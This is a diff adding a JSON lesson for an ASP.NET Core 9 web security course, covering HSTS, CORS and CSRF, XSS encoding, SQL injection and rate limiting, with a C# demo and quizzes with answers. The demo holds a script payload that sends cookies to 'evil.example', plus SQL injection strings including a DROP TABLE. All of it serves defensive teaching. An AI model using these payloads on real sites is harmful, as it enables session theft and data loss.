@@ -1,0 +1,527 @@
+{
+  "id": "web-security",
+  "title": "Web security essentials",
+  "intro": "Most breaches come from a handful of well-known mistakes, the ones in the **OWASP Top 10**. This lesson runs an ASP.NET Core 9 app and attacks it: plain HTTP and **HSTS**, **CORS** from an allowed and a hostile origin, a **cross-site scripting** payload with and without encoding, **SQL injection** against a real SQLite database, and a login endpoint behind a **rate limiter**. It closes with secrets handling and how the Top 10 maps to the lessons you've already done.",
+  "caseStudy": {
+    "title": "CORS was locked down, and money still moved",
+    "question": "An API allows CORS only from `https://app.shop.com`. A security test shows that a page on `evil.example` can still make a logged-in user's browser trigger `/transfer`. The team says CORS should have blocked it. Why didn't it?",
+    "answer": "**CORS is not a server-side access control.** It tells the browser whether *JavaScript on another origin may read the response*. Simple requests (a GET, or a form POST without custom headers) are sent without a preflight, so the server still executes them. We measured it: a form POST with `Origin: https://evil.example` returned **200** and the transfer counter went to **1**; the response just lacked `Access-Control-Allow-Origin`, so the attacker's script couldn't read it.\n\nThe browser had attached the user's cookie, so this is **CSRF**. Defend with antiforgery tokens (the cookie lesson), `SameSite` cookies, requiring a custom header or JSON content type (which forces a preflight), or bearer tokens instead of cookies for APIs."
+  },
+  "diagram": {
+    "width": 800,
+    "height": 440,
+    "legend": [
+      {
+        "tone": "blue",
+        "label": "transport"
+      },
+      {
+        "tone": "amber",
+        "label": "encoding"
+      },
+      {
+        "tone": "violet",
+        "label": "abuse / secrets"
+      },
+      {
+        "tone": "green",
+        "label": "defended"
+      },
+      {
+        "tone": "red",
+        "label": "exploited"
+      }
+    ],
+    "elements": [
+      {
+        "id": "zt",
+        "kind": "zone",
+        "x": 20,
+        "y": 20,
+        "w": 370,
+        "h": 196,
+        "label": "Transport and CORS",
+        "tone": "blue"
+      },
+      {
+        "id": "t-https",
+        "kind": "chip",
+        "x": 35,
+        "y": 54,
+        "w": 340,
+        "h": 28,
+        "label": "http:// request: 307 to https://",
+        "tone": "blue"
+      },
+      {
+        "id": "t-hsts",
+        "kind": "chip",
+        "x": 35,
+        "y": 92,
+        "w": 340,
+        "h": 28,
+        "label": "HSTS: max-age=2592000 (30 days)",
+        "tone": "blue"
+      },
+      {
+        "id": "t-cors",
+        "kind": "chip",
+        "x": 35,
+        "y": 130,
+        "w": 340,
+        "h": 28,
+        "label": "preflight: app.shop.com allowed, evil none",
+        "tone": "green"
+      },
+      {
+        "id": "t-post",
+        "kind": "chip",
+        "x": 35,
+        "y": 168,
+        "w": 340,
+        "h": 28,
+        "label": "evil form POST still ran: transfers 1",
+        "tone": "red"
+      },
+      {
+        "id": "zx",
+        "kind": "zone",
+        "x": 410,
+        "y": 20,
+        "w": 370,
+        "h": 196,
+        "label": "XSS and output encoding",
+        "tone": "amber"
+      },
+      {
+        "id": "x-raw",
+        "kind": "chip",
+        "x": 425,
+        "y": 54,
+        "w": 340,
+        "h": 28,
+        "label": "concatenated HTML: live <script>",
+        "tone": "red"
+      },
+      {
+        "id": "x-html",
+        "kind": "chip",
+        "x": 425,
+        "y": 92,
+        "w": 340,
+        "h": 28,
+        "label": "HtmlEncoder: &lt;script&gt;",
+        "tone": "green"
+      },
+      {
+        "id": "x-attr",
+        "kind": "chip",
+        "x": 425,
+        "y": 130,
+        "w": 340,
+        "h": 28,
+        "label": "attribute: \" becomes &quot;",
+        "tone": "amber"
+      },
+      {
+        "id": "x-js",
+        "kind": "chip",
+        "x": 425,
+        "y": 168,
+        "w": 340,
+        "h": 28,
+        "label": "in JavaScript: JavaScriptEncoder",
+        "tone": "amber"
+      },
+      {
+        "id": "zs",
+        "kind": "zone",
+        "x": 20,
+        "y": 228,
+        "w": 370,
+        "h": 196,
+        "label": "SQL injection",
+        "tone": "red"
+      },
+      {
+        "id": "s-or",
+        "kind": "chip",
+        "x": 35,
+        "y": 262,
+        "w": 340,
+        "h": 28,
+        "label": "' OR '1'='1 concatenated: 3 rows",
+        "tone": "red"
+      },
+      {
+        "id": "s-param",
+        "kind": "chip",
+        "x": 35,
+        "y": 298,
+        "w": 340,
+        "h": 28,
+        "label": "same input as a parameter: 0 rows",
+        "tone": "green"
+      },
+      {
+        "id": "s-drop",
+        "kind": "chip",
+        "x": 35,
+        "y": 334,
+        "w": 340,
+        "h": 28,
+        "label": "'; DROP TABLE users: table gone",
+        "tone": "red"
+      },
+      {
+        "id": "s-safe",
+        "kind": "chip",
+        "x": 35,
+        "y": 370,
+        "w": 340,
+        "h": 28,
+        "label": "as a parameter: 3 users still there",
+        "tone": "green"
+      },
+      {
+        "id": "zr",
+        "kind": "zone",
+        "x": 410,
+        "y": 228,
+        "w": 370,
+        "h": 196,
+        "label": "Abuse and secrets",
+        "tone": "violet"
+      },
+      {
+        "id": "r-limit",
+        "kind": "chip",
+        "x": 425,
+        "y": 262,
+        "w": 340,
+        "h": 28,
+        "label": "7 logins, limit 5: 200 ×5, then 429",
+        "tone": "violet"
+      },
+      {
+        "id": "r-503",
+        "kind": "chip",
+        "x": 425,
+        "y": 298,
+        "w": 340,
+        "h": 28,
+        "label": "default rejection status: 503",
+        "tone": "amber"
+      },
+      {
+        "id": "r-secrets",
+        "kind": "chip",
+        "x": 425,
+        "y": 334,
+        "w": 340,
+        "h": 28,
+        "label": "secrets: Key Vault, never in git",
+        "tone": "violet"
+      },
+      {
+        "id": "r-owasp",
+        "kind": "chip",
+        "x": 425,
+        "y": 370,
+        "w": 340,
+        "h": 28,
+        "label": "OWASP Top 10: access control first",
+        "tone": "violet"
+      }
+    ]
+  },
+  "steps": [
+    {
+      "title": "HTTPS everywhere, then HSTS",
+      "kind": "setup",
+      "text": "`UseHttpsRedirection` answered a plain `http://` request with **307** to `https://shop.local/balance`. But that first request was still sent in clear text, where an attacker on the network could intercept it. `UseHsts` fixes the next visits: the HTTPS response carried `Strict-Transport-Security: max-age=2592000` (**30 days**), so the browser will only use HTTPS for that host.\n\nIn production, raise `MaxAge` to a year and consider `IncludeSubDomains` and preload. HSTS isn't sent for localhost. Behind a load balancer or proxy, configure forwarded headers so the app knows the original scheme. TLS itself is handled by Kestrel or the proxy: TLS 1.2+ only.",
+      "show": [
+        "zt",
+        "t-https",
+        "t-hsts"
+      ],
+      "focus": [
+        "t-https",
+        "t-hsts"
+      ],
+      "metrics": [
+        {
+          "label": "http://",
+          "value": "307 to https"
+        },
+        {
+          "label": "HSTS",
+          "value": "30 days default"
+        }
+      ]
+    },
+    {
+      "title": "CORS: who may read responses",
+      "kind": "insight",
+      "text": "Browsers block JavaScript from reading responses from other origins unless the server opts in. Our policy allowed `https://app.shop.com` with credentials. The **preflight** (`OPTIONS`) from that origin got **204** with `Access-Control-Allow-Origin: https://app.shop.com` and `Allow-Credentials: true`; from `evil.example`, **204** with no Allow-Origin, so the browser refuses.\n\nList exact origins. `AllowAnyOrigin` together with `AllowCredentials` is refused by ASP.NET Core: **InvalidOperationException**, 'the CORS protocol does not allow… a wildcard origin and credentials'. Reflecting whatever `Origin` arrives has the same effect, so don't do it.",
+      "show": [
+        "t-cors"
+      ],
+      "focus": [
+        "t-cors"
+      ],
+      "metrics": [
+        {
+          "label": "Allowed origin",
+          "value": "Allow-Origin set",
+          "tone": "ok"
+        },
+        {
+          "label": "Other origin",
+          "value": "no header"
+        },
+        {
+          "label": "* + credentials",
+          "value": "exception",
+          "tone": "ok"
+        }
+      ]
+    },
+    {
+      "title": "What CORS doesn't stop",
+      "kind": "insight",
+      "text": "CORS only decides whether the **browser lets script read** the response. A simple GET from `evil.example` still ran on the server: **200 \"balance 1,250 EUR\"**, just without the CORS header. A simple **form POST** to `/transfer` also ran: **200**, and the server's transfer counter reached **1**.\n\nIf the user's cookie is sent with that POST, that's **cross-site request forgery**. CORS is not an access control; authorization and CSRF defences are: antiforgery tokens, `SameSite=Lax` or `Strict` cookies, and APIs that require JSON or a custom header (which triggers a preflight).",
+      "show": [
+        "t-post"
+      ],
+      "focus": [
+        "t-post"
+      ],
+      "metrics": [
+        {
+          "label": "Hostile form POST",
+          "value": "executed",
+          "tone": "risk",
+          "icon": "alert"
+        }
+      ],
+      "question": {
+        "prompt": "A page on another origin submits a form POST to your API. Your CORS policy doesn't allow that origin. What happens?",
+        "options": [
+          "The server rejects it with 403",
+          "The request still executes; the browser just won't let the page read the response",
+          "The browser doesn't send it",
+          "CORS returns 401"
+        ],
+        "answer": 1,
+        "explanation": "Use antiforgery tokens and SameSite cookies against CSRF."
+      }
+    },
+    {
+      "title": "XSS and output encoding",
+      "kind": "insight",
+      "text": "**Cross-site scripting** happens when user input is written into a page as markup. Our `/search-raw` built HTML by concatenation, and the response contained a live **`<script>`** that would send the user's cookie to the attacker. `/search` encoded the input with `HtmlEncoder`: `&lt;script&gt;fetch(&#x27;…`, displayed as text, never run.\n\nRazor does this automatically for `@value`; the danger is `Html.Raw`, `MarkupString` and string-built HTML. Encoding depends on context: in attributes, `\"` became `&quot;`; inside JavaScript, use `JavaScriptEncoder` (`'` became `\\u0027`). Add a **Content-Security-Policy** header as a second line of defence, and `HttpOnly` cookies so script can't read them.",
+      "show": [
+        "zx",
+        "x-raw",
+        "x-html",
+        "x-attr",
+        "x-js"
+      ],
+      "focus": [
+        "x-raw",
+        "x-html"
+      ],
+      "metrics": [
+        {
+          "label": "Concatenated",
+          "value": "live <script>",
+          "tone": "risk",
+          "icon": "alert"
+        },
+        {
+          "label": "Encoded",
+          "value": "shown as text",
+          "tone": "ok"
+        }
+      ],
+      "question": {
+        "prompt": "Which Razor construct can reintroduce XSS?",
+        "options": [
+          "@Model.Name",
+          "Html.Raw(userInput)",
+          "@Html.DisplayFor",
+          "asp-for"
+        ],
+        "answer": 1,
+        "explanation": "@ encodes; Raw writes markup as-is."
+      }
+    },
+    {
+      "title": "SQL injection and parameters",
+      "kind": "insight",
+      "text": "Concatenating input into SQL lets the input become code. With `name = ' OR '1'='1`, the concatenated query returned **3** rows (every user); as a **parameter** it returned **0**, because the value is only ever data. Worse, `x'; DROP TABLE users; --` concatenated **dropped the table** (the provider runs multiple statements), while the parameterized query returned **0** rows and all **3** users remained.\n\nAlways parameterize: `SqlParameter`, Dapper's anonymous objects, and EF Core LINQ do it for you. In EF Core, `FromSql($\"… {name}\")` turns interpolations into parameters, but `FromSqlRaw` with string concatenation does not. Run the app's database login with least privilege, so it couldn't drop a table anyway.",
+      "show": [
+        "zs",
+        "s-or",
+        "s-param",
+        "s-drop",
+        "s-safe"
+      ],
+      "focus": [
+        "s-or",
+        "s-drop",
+        "s-safe"
+      ],
+      "metrics": [
+        {
+          "label": "' OR '1'='1",
+          "value": "3 rows leaked",
+          "tone": "risk"
+        },
+        {
+          "label": "DROP TABLE",
+          "value": "table gone",
+          "tone": "risk",
+          "icon": "alert"
+        },
+        {
+          "label": "Parameterized",
+          "value": "0 rows, safe",
+          "tone": "ok"
+        }
+      ]
+    },
+    {
+      "title": "Rate limiting",
+      "kind": "insight",
+      "text": "Login, password reset and expensive endpoints need limits against brute force and abuse. `AddRateLimiter` with a fixed window of **5** per minute on `/login`: seven quick attempts returned **200, 200, 200, 200, 200, 429, 429**.\n\nTwo details. The default `RejectionStatusCode` is **503**, which tells clients the server is down; set **429 Too Many Requests**. Partition limits per user or IP (`PartitionedRateLimiter`), and remember that in-process limits are per instance: behind several servers, limit at the gateway or with a shared store such as Redis.",
+      "show": [
+        "zr",
+        "r-limit",
+        "r-503"
+      ],
+      "focus": [
+        "r-limit",
+        "r-503"
+      ],
+      "metrics": [
+        {
+          "label": "6th and 7th",
+          "value": "429",
+          "tone": "ok"
+        },
+        {
+          "label": "Default status",
+          "value": "503",
+          "tone": "warn"
+        }
+      ]
+    },
+    {
+      "title": "Secrets and the OWASP Top 10",
+      "kind": "insight",
+      "text": "**Secrets** (connection strings, API keys, signing keys) never go in source control or `appsettings.json`. Use **user-secrets** in development, and **Azure Key Vault** or environment variables from your platform in production, ideally reached with a **managed identity** so there's no secret to store at all. Rotate anything that leaks, and scan repositories for keys.\n\nThe **OWASP Top 10** (2021) starts with **broken access control** (the resource-based checks from module 17), then cryptographic failures, injection, insecure design, misconfiguration, vulnerable components (`dotnet list package --vulnerable`), authentication failures, integrity failures, logging and monitoring gaps, and SSRF.",
+      "show": [
+        "r-secrets",
+        "r-owasp"
+      ],
+      "focus": [
+        "r-secrets",
+        "r-owasp"
+      ],
+      "metrics": [
+        {
+          "label": "#1 risk",
+          "value": "broken access control"
+        },
+        {
+          "label": "Secrets",
+          "value": "Key Vault + managed identity",
+          "icon": "steps"
+        }
+      ]
+    },
+    {
+      "title": "Web security, in one picture",
+      "kind": "recap",
+      "text": "Redirect to HTTPS (**307**) and send **HSTS**. Allow exact CORS origins, and remember CORS only stops script reading responses: a hostile form POST still **executed**, so defend against CSRF separately. Encode output for its context (`<script>` became text); parameterize every query (**3** rows leaked and a table dropped by concatenation, **0** with parameters). Rate-limit logins with **429**, not the default 503.\n\nKeep secrets in Key Vault, and start every review with access control.",
+      "focus": [
+        "t-hsts",
+        "t-post",
+        "x-html",
+        "s-drop",
+        "r-limit"
+      ],
+      "metrics": [
+        {
+          "label": "Rule",
+          "value": "encode output, parameterize input, deny by default",
+          "icon": "steps"
+        }
+      ]
+    }
+  ],
+  "wrapUp": {
+    "interviewAnswer": "I start with transport: HTTPS only, `UseHttpsRedirection` and `UseHsts` with a long max-age, TLS 1.2 or later, and forwarded headers behind a proxy. **CORS** relaxes the browser's same-origin policy for reading responses, so I list exact origins and never combine a wildcard with credentials; it is not an access control, because simple requests still execute on the server. **CSRF** is handled with antiforgery tokens, SameSite cookies, or bearer tokens for APIs.\n\n**XSS** is prevented by context-aware output encoding (Razor's `@` does HTML encoding; avoid `Html.Raw`), a Content-Security-Policy and HttpOnly cookies. **SQL injection** is prevented by always using parameters (ADO.NET parameters, Dapper, EF Core LINQ or `FromSql` with interpolation) plus least-privilege database accounts. I rate-limit logins and expensive endpoints with `AddRateLimiter`, returning 429, partitioned per user or IP. Secrets live in Key Vault, accessed with managed identities, never in source control. And I review against the OWASP Top 10, where broken access control is number one, so every endpoint checks not just that the user is signed in but that they may touch that resource.",
+    "codeCaption": "ASP.NET Core 9 on TestServer: HTTPS redirection and HSTS, a CORS policy tested from allowed and hostile origins (including a form POST that still executes), XSS with concatenated vs encoded output, SQL injection against in-memory SQLite, and a fixed-window rate limiter on login (references the ASP.NET Core shared framework and the TestHost and Microsoft.Data.Sqlite packages)",
+    "code": "// Web security essentials in ASP.NET Core: HTTPS redirection and HSTS, CORS (and what it doesn't stop),\n// XSS and output encoding, SQL injection vs parameters, and rate limiting.\nusing System.Text.Encodings.Web;\nusing System.Threading.RateLimiting;\nusing Microsoft.AspNetCore.Builder;\nusing Microsoft.AspNetCore.Cors.Infrastructure;\nusing Microsoft.AspNetCore.Hosting;\nusing Microsoft.AspNetCore.Http;\nusing Microsoft.AspNetCore.RateLimiting;\nusing Microsoft.AspNetCore.TestHost;\nusing Microsoft.Data.Sqlite;\nusing Microsoft.Extensions.DependencyInjection;\nusing Microsoft.Extensions.Hosting;\nusing Microsoft.Extensions.Logging;\n\nvar b = WebApplication.CreateBuilder(new WebApplicationOptions { EnvironmentName = Environments.Production });\nb.WebHost.UseTestServer();\nb.Logging.ClearProviders();\nb.Services.AddHttpsRedirection(o => o.HttpsPort = 443);\nb.Services.AddHsts(o => { });\nb.Services.AddCors(o => o.AddPolicy(\"spa\", p => p.WithOrigins(\"https://app.shop.com\").AllowAnyHeader().WithMethods(\"GET\", \"POST\").AllowCredentials()));\nb.Services.AddRateLimiter(o =>\n{\n    o.AddFixedWindowLimiter(\"login\", w => { w.PermitLimit = 5; w.Window = TimeSpan.FromMinutes(1); w.QueueLimit = 0; });\n    o.RejectionStatusCode = StatusCodes.Status429TooManyRequests;   // the default is 503\n});\nvar app = b.Build();\napp.UseHsts();\napp.UseHttpsRedirection();\napp.UseCors();\napp.UseRateLimiter();\n\nvar transfers = 0;\napp.MapGet(\"/balance\", () => \"balance 1,250 EUR\").RequireCors(\"spa\");\napp.MapPost(\"/transfer\", () => { transfers++; return \"transferred\"; }).RequireCors(\"spa\");\napp.MapGet(\"/search-raw\", (string q) => Results.Content($\"<p>Results for {q}</p>\", \"text/html\"));\napp.MapGet(\"/search\", (string q) => Results.Content($\"<p>Results for {HtmlEncoder.Default.Encode(q)}</p>\", \"text/html\"));\napp.MapPost(\"/login\", () => \"checked\").RequireRateLimiting(\"login\");\nawait app.StartAsync();\nvar http = app.GetTestServer().CreateClient();\nhttp.BaseAddress = new Uri(\"https://shop.local\");\n\nasync Task<HttpResponseMessage> Send(HttpMethod m, string url, params (string, string)[] headers)\n{\n    var req = new HttpRequestMessage(m, url);\n    foreach (var (k, v) in headers) req.Headers.TryAddWithoutValidation(k, v);\n    return await http.SendAsync(req);\n}\nstring H(HttpResponseMessage r, string name) => r.Headers.TryGetValues(name, out var v) ? string.Join(\",\", v) : \"(none)\";\n\n// 1) HTTPS redirection and HSTS\nvar plain = await Send(HttpMethod.Get, \"http://shop.local/balance\");\nConsole.WriteLine($\"1) http:// request: {(int)plain.StatusCode} to {plain.Headers.Location}\");\nvar secure = await Send(HttpMethod.Get, \"https://shop.local/balance\");\nConsole.WriteLine($\"1) https:// response: {(int)secure.StatusCode}, Strict-Transport-Security: {H(secure, \"Strict-Transport-Security\")}\");\n\n// 2) CORS\nvar pre = await Send(HttpMethod.Options, \"/transfer\", (\"Origin\", \"https://app.shop.com\"), (\"Access-Control-Request-Method\", \"POST\"), (\"Access-Control-Request-Headers\", \"content-type\"));\nConsole.WriteLine($\"2) preflight from app.shop.com: {(int)pre.StatusCode}, Allow-Origin {H(pre, \"Access-Control-Allow-Origin\")}, Allow-Credentials {H(pre, \"Access-Control-Allow-Credentials\")}\");\nvar preEvil = await Send(HttpMethod.Options, \"/transfer\", (\"Origin\", \"https://evil.example\"), (\"Access-Control-Request-Method\", \"POST\"));\nConsole.WriteLine($\"2) preflight from evil.example: {(int)preEvil.StatusCode}, Allow-Origin {H(preEvil, \"Access-Control-Allow-Origin\")}\");\nvar evilGet = await Send(HttpMethod.Get, \"/balance\", (\"Origin\", \"https://evil.example\"));\nConsole.WriteLine($\"2) simple GET from evil.example: {(int)evilGet.StatusCode} \\\"{await evilGet.Content.ReadAsStringAsync()}\\\", Allow-Origin {H(evilGet, \"Access-Control-Allow-Origin\")}  (the browser hides it)\");\nvar evilPost = new HttpRequestMessage(HttpMethod.Post, \"/transfer\") { Content = new FormUrlEncodedContent(new Dictionary<string, string> { [\"to\"] = \"mallory\" }) };\nevilPost.Headers.Add(\"Origin\", \"https://evil.example\");\nvar ep = await http.SendAsync(evilPost);\nConsole.WriteLine($\"2) simple form POST from evil.example: {(int)ep.StatusCode}; transfers executed on the server: {transfers}\");\ntry { new CorsPolicyBuilder().AllowAnyOrigin().AllowCredentials().Build(); }\ncatch (InvalidOperationException e) { Console.WriteLine($\"2) AllowAnyOrigin + AllowCredentials: {e.GetType().Name}: {e.Message.Split('.')[0]}\"); }\n\n// 3) XSS and output encoding\nvar payload = \"<script>fetch('https://evil.example/?c='+document.cookie)</script>\";\nvar raw = await (await Send(HttpMethod.Get, \"/search-raw?q=\" + Uri.EscapeDataString(payload))).Content.ReadAsStringAsync();\nvar enc = await (await Send(HttpMethod.Get, \"/search?q=\" + Uri.EscapeDataString(payload))).Content.ReadAsStringAsync();\nConsole.WriteLine($\"3) concatenated HTML contains a live <script>: {raw.Contains(\"<script>\")}\");\nConsole.WriteLine($\"3) HtmlEncoder output: {enc[..60]}…\");\nConsole.WriteLine($\"3) attribute value with a quote: {HtmlEncoder.Default.Encode(\"\\\" onmouseover=\\\"alert(1)\")}\");\nConsole.WriteLine($\"3) inside a <script> block use JavaScriptEncoder: {JavaScriptEncoder.Default.Encode(\"';alert(1);//\")}\");\n\n// 4) SQL injection\nusing var db = new SqliteConnection(\"Data Source=:memory:\");\ndb.Open();\nnew SqliteCommand(\"CREATE TABLE users(name TEXT, email TEXT); INSERT INTO users VALUES ('ana','ana@shop.com'),('ben','ben@shop.com'),('cy','cy@shop.com');\", db).ExecuteNonQuery();\nint CountRaw(string name)\n{\n    using var cmd = new SqliteCommand($\"SELECT COUNT(*) FROM users WHERE name = '{name}'\", db);\n    return Convert.ToInt32(cmd.ExecuteScalar());\n}\nint CountParam(string name)\n{\n    using var cmd = new SqliteCommand(\"SELECT COUNT(*) FROM users WHERE name = $name\", db);\n    cmd.Parameters.AddWithValue(\"$name\", name);\n    return Convert.ToInt32(cmd.ExecuteScalar());\n}\nConsole.WriteLine($\"4) name = ana: concatenated {CountRaw(\"ana\")}, parameterized {CountParam(\"ana\")}\");\nConsole.WriteLine($\"4) name = ' OR '1'='1: concatenated {CountRaw(\"' OR '1'='1\")} rows, parameterized {CountParam(\"' OR '1'='1\")}\");\nConsole.WriteLine($\"4) parameterized with '; DROP TABLE users; --: {CountParam(\"x'; DROP TABLE users; --\")} rows, table still there: {Convert.ToInt32(new SqliteCommand(\"SELECT COUNT(*) FROM users\", db).ExecuteScalar())} users\");\ntry { CountRaw(\"x'; DROP TABLE users; --\"); } catch (SqliteException) { }\nvar exists = Convert.ToInt32(new SqliteCommand(\"SELECT COUNT(*) FROM sqlite_master WHERE name = 'users'\", db).ExecuteScalar());\nConsole.WriteLine($\"4) concatenated with '; DROP TABLE users; --: users table exists afterwards: {exists == 1}\");\n\n// 5) Rate limiting\nvar codes = new List<int>();\nfor (int i = 0; i < 7; i++) codes.Add((int)(await Send(HttpMethod.Post, \"/login\")).StatusCode);\nConsole.WriteLine($\"5) 7 logins in a minute, limit 5: {string.Join(\", \", codes)}\");\nConsole.WriteLine($\"5) RateLimiterOptions default RejectionStatusCode: {new RateLimiterOptions().RejectionStatusCode}\");",
+    "codeStandalone": false,
+    "traps": [
+      "Treating CORS as protection against requests from other sites.",
+      "AllowAnyOrigin with credentials, or echoing back any Origin.",
+      "Building HTML or SQL by string concatenation.",
+      "Html.Raw or MarkupString on user input.",
+      "Using FromSqlRaw with concatenated input in EF Core.",
+      "Leaving the rate limiter's default 503 status, or limiting per instance only.",
+      "Committing secrets to git or appsettings.json.",
+      "Short HSTS max-age, or forgetting forwarded headers behind a proxy."
+    ]
+  },
+  "quiz": [
+    {
+      "prompt": "What does HSTS do?",
+      "options": [
+        "Encrypts cookies",
+        "Tells the browser to use only HTTPS for the host for max-age",
+        "Redirects HTTP to HTTPS on the server",
+        "Blocks CORS"
+      ],
+      "answer": 1,
+      "explanation": "Redirection handles the first visit; HSTS the following ones."
+    },
+    {
+      "prompt": "Why is AllowAnyOrigin().AllowCredentials() rejected?",
+      "options": [
+        "It's slow",
+        "Any site could make credentialed requests and read the responses",
+        "Credentials need HTTP/2",
+        "It isn't; it's the default"
+      ],
+      "answer": 1,
+      "explanation": "ASP.NET Core throws InvalidOperationException."
+    },
+    {
+      "prompt": "How do you prevent SQL injection?",
+      "options": [
+        "Escape quotes by hand",
+        "Pass input as parameters",
+        "Validate length only",
+        "Use stored procedures with concatenated SQL"
+      ],
+      "answer": 1,
+      "explanation": "Parameters keep input as data: 0 rows, table intact."
+    },
+    {
+      "prompt": "What status should a rate limiter return when it rejects?",
+      "options": [
+        "503 (the default)",
+        "429 Too Many Requests",
+        "401",
+        "400"
+      ],
+      "answer": 1,
+      "explanation": "503 suggests an outage; 429 tells clients to slow down."
+    }
+  ]
+}
